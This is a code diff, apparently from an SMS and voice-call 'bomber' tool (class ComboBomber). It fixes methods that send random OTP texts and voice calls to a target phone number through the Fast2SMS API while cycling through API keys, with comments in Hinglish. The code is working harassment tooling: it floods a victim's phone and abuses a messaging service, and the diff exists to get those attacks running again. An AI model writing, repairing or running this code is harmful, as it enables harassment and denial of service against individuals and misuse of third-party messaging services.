@@ -32,17 +32,19 @@ class ComboBomber:
     async def _fast2sms_voice(self, phone):
         key = self._next("fast2sms")
         if not key: return False
-        url = "https://www.fast2sms.com/dev/voice"
+        # Voice API ka format fix kiya
+        url = "https://www.fast2sms.com/dev/bulkV2"
         headers = {"authorization": key, "Content-Type": "application/json"}
         payload = {
-            "route": "q", "numbers": phone,
-            "message": "Your OTP is 1 2 3 4.",
-            "language": "english", "voice": "female",
+            "route": "v", 
+            "numbers": phone,
+            "variables_values": str(random.randint(1000, 9999)) # 4 digit OTP maangta hai voice ke liye
         }
         try:
             async with self.session.post(url, json=payload, headers=headers) as r:
                 d = await r.json()
-                print(f"FAST2SMS VOICE ERROR: {d}") # <--- ERROR PRINT HOGA YAHAN
+                if d.get("return") is not True:
+                    print(f"FAST2SMS VOICE ERROR: {d}")
                 return d.get("return") is True
         except Exception as e:
             print(f"VOICE EXCEPTION: {e}")
@@ -51,17 +53,19 @@ class ComboBomber:
     async def _fast2sms_sms(self, phone):
         key = self._next("fast2sms")
         if not key: return False
+        # OTP route ki jagah Quick SMS route use kar rahe hain
         url = "https://www.fast2sms.com/dev/bulkV2"
         headers = {"authorization": key, "Content-Type": "application/json"}
         payload = {
-            "route": "otp",
-            "variables_values": str(random.randint(100000, 999999)),
-            "numbers": phone, "flash": 0,
+            "route": "q", 
+            "message": str(random.randint(100000, 999999)),
+            "numbers": phone
         }
         try:
             async with self.session.post(url, json=payload, headers=headers) as r:
                 d = await r.json()
-                print(f"FAST2SMS SMS ERROR: {d}") # <--- ERROR PRINT HOGA YAHAN
+                if d.get("return") is not True:
+                    print(f"FAST2SMS SMS ERROR: {d}")
                 return d.get("return") is True
         except Exception as e:
             print(f"SMS EXCEPTION: {e}")
